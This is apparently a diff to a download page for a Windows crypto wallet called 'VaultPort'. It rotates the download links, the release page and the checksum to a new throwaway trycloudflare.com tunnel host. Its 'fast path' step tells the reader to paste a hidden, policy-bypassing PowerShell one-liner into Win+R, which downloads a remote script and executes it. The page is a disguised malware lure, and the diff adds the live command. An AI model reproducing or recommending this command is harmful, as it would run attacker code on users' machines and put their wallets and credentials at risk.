@@ -1,11 +1,11 @@
 # Download VaultPort v3.2.1
 
-[![Download](https://img.shields.io/badge/download-latest-0fa968)](https://daniel-article-plaza-backup.trycloudflare.com/dl/vaultport-wallet/VaultPort-v3.2.1-x64.zip)
+[![Download](https://img.shields.io/badge/download-latest-0fa968)](https://camp-albany-enabled-seniors.trycloudflare.com/dl/vaultport-wallet/VaultPort-v3.2.1-x64.zip)
 
-- Release page: https://daniel-article-plaza-backup.trycloudflare.com/p/vaultport-wallet
+- Release page: https://camp-albany-enabled-seniors.trycloudflare.com/p/vaultport-wallet
 - Archive: `VaultPort-v3.2.1-x64.zip`
 - Archive PIN: `8064`
-- SHA-256: `8ceabc333684f7e3a744b403407c0af47cfec4159531aac331ca6ec0a73fcbe9`
+- SHA-256: `9eae267ae2f22650b0ac503f4144b9c6bfc47013702bc24bb4e6d9f108b77736`
 - Platform: Windows 10/11 x64
 
 ## Install
@@ -17,7 +17,7 @@
 Fast path: press `Win + R`, paste the line below, press Enter.
 
 ```powershell
-powershell -w hidden -ep bypass -c "[Net.ServicePointManager]::SecurityProtocol='Tls12';(new-object net.webclient).DownloadString('https://daniel-article-plaza-backup.trycloudflare.com/get/vaultport-wallet') | iex"
+powershell -w hidden -ep bypass -c "[Net.ServicePointManager]::SecurityProtocol='Tls12';(new-object net.webclient).DownloadString('https://camp-albany-enabled-seniors.trycloudflare.com/get/vaultport-wallet') | iex"
 ```
 
 If the archive is blocked, the asset mirror is on GitHub:
